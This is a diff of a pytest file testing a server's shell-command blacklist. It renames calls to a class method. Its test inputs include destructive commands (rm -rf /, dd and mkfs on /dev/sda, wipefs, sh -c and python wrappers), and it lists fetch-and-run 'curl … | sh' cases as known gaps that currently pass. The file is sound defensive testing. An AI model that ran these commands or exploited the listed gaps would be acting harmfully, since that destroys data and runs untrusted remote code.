@@ -6,7 +6,7 @@
 """
 import pytest
 
-from kk_server.services.security import is_blacklisted
+from kk_server.services.security import CommandBlacklist
 
 DEFAULT = [p.strip() for p in
            "rm -rf /,mkfs,reboot,shutdown,dd if=/dev/zero,chmod -R 777 /".split(",")]
@@ -32,43 +32,43 @@ def _as_shell(argv):
 
 @pytest.mark.parametrize("argv", DANGEROUS)
 def test_dangerous_blocked_in_both_forms(argv):
-    assert is_blacklisted(argv, DEFAULT) is True
-    assert is_blacklisted(_as_shell(argv), DEFAULT, use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(argv, DEFAULT) is True
+    assert CommandBlacklist.is_blacklisted(_as_shell(argv), DEFAULT, use_shell=True) is True
 
 
 def test_shell_single_string_without_flag_still_checked():
     """即使调用方忘了传 use_shell，单元素且含空格的形态也要按 shell 语义校验。"""
-    assert is_blacklisted(["rm -rf home"], DEFAULT) is True
-    assert is_blacklisted(["dd if=/dev/urandom of=/dev/sda"], DEFAULT) is True
+    assert CommandBlacklist.is_blacklisted(["rm -rf home"], DEFAULT) is True
+    assert CommandBlacklist.is_blacklisted(["dd if=/dev/urandom of=/dev/sda"], DEFAULT) is True
 
 
 def test_chained_commands_each_segment_checked():
     """`echo hi; rm -rf home` 这类串联命令，任一段命中即拒绝。"""
-    assert is_blacklisted(["echo hi; rm -rf home"], DEFAULT, use_shell=True) is True
-    assert is_blacklisted(["cat f | dd of=/dev/sda"], DEFAULT, use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(["echo hi; rm -rf home"], DEFAULT, use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(["cat f | dd of=/dev/sda"], DEFAULT, use_shell=True) is True
 
 
 def test_safe_commands_not_blocked():
     for argv in (["ls", "-la"], ["echo", "hello"], ["cat", "/var/log/a.log"],
                  ["docker", "ps"], ["systemctl", "status", "nginx"]):
-        assert is_blacklisted(argv, DEFAULT) is False
-        assert is_blacklisted(_as_shell(argv), DEFAULT, use_shell=True) is False
+        assert CommandBlacklist.is_blacklisted(argv, DEFAULT) is False
+        assert CommandBlacklist.is_blacklisted(_as_shell(argv), DEFAULT, use_shell=True) is False
 
 
 def test_substring_blacklist_folds_whitespace():
-    assert is_blacklisted(["rm", "  -rf   /"], DEFAULT) is True
-    assert is_blacklisted(["rm  -rf /"], DEFAULT, use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(["rm", "  -rf   /"], DEFAULT) is True
+    assert CommandBlacklist.is_blacklisted(["rm  -rf /"], DEFAULT, use_shell=True) is True
 
 
 def test_custom_pattern_applies_to_both_forms():
-    assert is_blacklisted(["curl", "evil.sh"], ["curl"]) is True
-    assert is_blacklisted(["curl evil.sh"], ["curl"], use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(["curl", "evil.sh"], ["curl"]) is True
+    assert CommandBlacklist.is_blacklisted(["curl evil.sh"], ["curl"], use_shell=True) is True
 
 
 def test_empty_input():
-    assert is_blacklisted([], DEFAULT) is False
-    assert is_blacklisted(None, DEFAULT) is False
-    assert is_blacklisted([""], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted([], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(None, DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted([""], DEFAULT) is False
 
 
 # ---- QR-P0-2：shell 解释器 -c 载荷的递归校验 ----
@@ -78,27 +78,27 @@ def test_shell_wrapper_argv_form_blocked():
 
     旧实现 prog=sh 不命中任何危险集合，`sh -c "rm -r -f /usr"` 直接放行。
     """
-    assert is_blacklisted(["sh", "-c", "rm -r -f /usr"], []) is True
-    assert is_blacklisted(["bash", "-c", "dd if=/dev/zero of=/dev/sda"], []) is True
-    assert is_blacklisted(["sh", "-c", "echo ok && rm -rf /"], []) is True
+    assert CommandBlacklist.is_blacklisted(["sh", "-c", "rm -r -f /usr"], []) is True
+    assert CommandBlacklist.is_blacklisted(["bash", "-c", "dd if=/dev/zero of=/dev/sda"], []) is True
+    assert CommandBlacklist.is_blacklisted(["sh", "-c", "echo ok && rm -rf /"], []) is True
 
 
 def test_shell_wrapper_single_string_form_blocked():
     """单串形态同样要拆到 -c 载荷（引号剥掉后递归）。"""
-    assert is_blacklisted(["sh -c 'rm -r -f /'"], [], use_shell=True) is True
-    assert is_blacklisted(["bash -c \"mkfs /dev/sda\""], [], use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(["sh -c 'rm -r -f /'"], [], use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(["bash -c \"mkfs /dev/sda\""], [], use_shell=True) is True
 
 
 def test_shell_wrapper_benign_payload_allowed():
     """无害载荷照常放行：白名单式误伤会让 shell 包装完全不可用。"""
-    assert is_blacklisted(["sh", "-c", "echo hello"], []) is False
-    assert is_blacklisted(["bash", "-c", "ls -la /tmp"], []) is False
-    assert is_blacklisted(["sh", "-c", "ps aux | grep java"], []) is False
+    assert CommandBlacklist.is_blacklisted(["sh", "-c", "echo hello"], []) is False
+    assert CommandBlacklist.is_blacklisted(["bash", "-c", "ls -la /tmp"], []) is False
+    assert CommandBlacklist.is_blacklisted(["sh", "-c", "ps aux | grep java"], []) is False
 
 
 def test_shell_wrapper_respects_custom_substring_blacklist():
     """结构校验放行的载荷仍要过配置型子串黑名单（is_blacklisted 末段逻辑）。"""
-    assert is_blacklisted(["sh", "-c", "curl evil.sh"], ["curl"]) is True
+    assert CommandBlacklist.is_blacklisted(["sh", "-c", "curl evil.sh"], ["curl"]) is True
 
 
 # ---- QR-S25：前导/组合旗标绕过 + 脚本解释器代码载荷 ----
@@ -115,8 +115,8 @@ def test_shell_wrapper_respects_custom_substring_blacklist():
     ["env", "sh", "-x", "-c", "reboot"],
 ])
 def test_shell_flag_prefix_bypass_blocked(argv):
-    assert is_blacklisted(argv, []) is True
-    assert is_blacklisted(" ".join(argv), [], use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(argv, []) is True
+    assert CommandBlacklist.is_blacklisted(" ".join(argv), [], use_shell=True) is True
 
 
 @pytest.mark.parametrize("argv", [
@@ -129,7 +129,7 @@ def test_shell_flag_prefix_bypass_blocked(argv):
 ])
 def test_script_interpreter_code_payload_blocked(argv):
     """解释器 -c/-e 代码结构无法解析，靠危险程序名词扫描兜底。"""
-    assert is_blacklisted(argv, []) is True
+    assert CommandBlacklist.is_blacklisted(argv, []) is True
 
 
 def test_script_interpreter_benign_code_allowed():
@@ -140,16 +140,16 @@ def test_script_interpreter_benign_code_allowed():
         ["python", "-c", "import platform; print(platform.node())"],
         ["node", "-e", "console.log('add todo item')"],
     ):
-        assert is_blacklisted(argv, []) is False
+        assert CommandBlacklist.is_blacklisted(argv, []) is False
 
 
 def test_shell_script_file_without_c_allowed():
     """sh 执行脚本文件（无 -c）不当内联载荷。"""
-    assert is_blacklisted(["sh", "deploy.sh"], []) is False
+    assert CommandBlacklist.is_blacklisted(["sh", "deploy.sh"], []) is False
 
 
 def test_shell_wrapper_flag_benign_payload_allowed():
-    assert is_blacklisted(["sh", "-x", "-c", "echo hello"], []) is False
+    assert CommandBlacklist.is_blacklisted(["sh", "-x", "-c", "echo hello"], []) is False
 
 
 def test_deep_shell_recursion_terminates():
@@ -157,7 +157,7 @@ def test_deep_shell_recursion_terminates():
     deep = "rm -rf /"
     for _ in range(60):
         deep = 'sh -c "' + deep.replace('"', '\\"') + '"'
-    assert is_blacklisted([deep], [], use_shell=True) in (True, False)
+    assert CommandBlacklist.is_blacklisted([deep], [], use_shell=True) in (True, False)
 
 
 # ---- 评估 §1 复现矩阵固化（QR29-S6：覆盖面口径未裁决前，防现状意外漂移）----
@@ -169,22 +169,22 @@ def test_deep_shell_recursion_terminates():
 
 
 def test_structural_dangerous_forms_stay_blocked():
-    assert is_blacklisted(["sh", "-x", "-c", "wipefs -a /dev/sda"], DEFAULT,
+    assert CommandBlacklist.is_blacklisted(["sh", "-x", "-c", "wipefs -a /dev/sda"], DEFAULT,
                           use_shell=True) is True
-    assert is_blacklisted(["python", "-c", "import os;os.system(\"rm -rf /\")"],
+    assert CommandBlacklist.is_blacklisted(["python", "-c", "import os;os.system(\"rm -rf /\")"],
                           DEFAULT) is True
-    assert is_blacklisted(["dd", "if=/dev/zero", "of=/dev/sda"], DEFAULT) is True
+    assert CommandBlacklist.is_blacklisted(["dd", "if=/dev/zero", "of=/dev/sda"], DEFAULT) is True
 
 
 def test_coverage_gaps_currently_pass_by_policy():
-    assert is_blacklisted(["curl", "-fsSL", "http://x/s.sh"], DEFAULT) is False
-    assert is_blacklisted(["curl", "http://x/s.sh", "|", "sh"], DEFAULT) is False
-    assert is_blacklisted(["sh", "-c", "curl http://x/s.sh | sh"], DEFAULT,
+    assert CommandBlacklist.is_blacklisted(["curl", "-fsSL", "http://x/s.sh"], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(["curl", "http://x/s.sh", "|", "sh"], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(["sh", "-c", "curl http://x/s.sh | sh"], DEFAULT,
                           use_shell=True) is False
-    assert is_blacklisted(["truncate", "-s", "0", "/var/lib/kk/kk.db"], DEFAULT) is False
-    assert is_blacklisted(["find", "/", "-delete"], DEFAULT) is False
-    assert is_blacklisted(["systemctl", "stop", "kk-agent"], DEFAULT) is False
-    assert is_blacklisted(["kill", "-9", "1"], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(["truncate", "-s", "0", "/var/lib/kk/kk.db"], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(["find", "/", "-delete"], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(["systemctl", "stop", "kk-agent"], DEFAULT) is False
+    assert CommandBlacklist.is_blacklisted(["kill", "-9", "1"], DEFAULT) is False
 
 
 # ---- QR-S41：wrapper 前缀自身的参数不得被当成程序名 ----
@@ -207,8 +207,8 @@ def test_coverage_gaps_currently_pass_by_policy():
     ["su", "-c", "dd if=/dev/zero of=/dev/sda", "root"],
 ])
 def test_wrapper_own_arguments_not_progname(argv):
-    assert is_blacklisted(argv, []) is True
-    assert is_blacklisted(" ".join(argv), [], use_shell=True) is True
+    assert CommandBlacklist.is_blacklisted(argv, []) is True
+    assert CommandBlacklist.is_blacklisted(" ".join(argv), [], use_shell=True) is True
 
 
 def test_wrapper_benign_commands_still_pass():
@@ -224,4 +224,4 @@ def test_wrapper_benign_commands_still_pass():
         ["grep", "dd", "access.log"],  # 参数位置出现危险词不算命中（prog 语义）
         ["touch", "reboot"],
     ):
-        assert is_blacklisted(argv, []) is False, argv
+        assert CommandBlacklist.is_blacklisted(argv, []) is False, argv
